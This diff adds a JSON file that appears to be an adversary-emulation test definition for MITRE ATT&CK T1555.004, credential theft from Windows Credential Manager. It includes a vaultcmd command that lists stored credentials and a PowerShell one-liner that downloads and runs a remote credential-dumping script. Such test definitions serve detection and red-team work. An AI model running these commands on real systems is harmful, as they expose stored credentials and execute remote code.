@@ -1,0 +1,19 @@
+{
+  "ID": "T1555.004",
+  "Title": "Credentials from Password Stores: Windows Credential Manager",
+  "Description": "Adversaries access the Windows Credential Manager to obtain credentials stored for websites, applications, and devices that authenticate via NTLM or Kerberos.",
+  "atomic_tests": [
+    {
+      "title": "Access Saved Credentials via VaultCmd",
+      "auto_generated_guid": "9c2dd36d-5c8b-4b29-8d72-a11b0d5d7439",
+      "description": "Uses the native vaultcmd.exe utility to list credentials currently stored in the Windows Credentials vault of Credential Manager.",
+      "command": "vaultcmd /listcreds:\"Windows Credentials\"\n"
+    },
+    {
+      "title": "WinPwn - Loot local Credentials - Invoke-WCMDump",
+      "auto_generated_guid": "fa714db1-63dd-479e-a58e-7b2b52ca5997",
+      "description": "Downloads and runs the Invoke-WCMDump script to dump credentials from Windows Credential Manager.",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Creds/master/obfuscatedps/DumpWCM.ps1')\nInvoke-WCMDump\n"
+    }
+  ]
+}
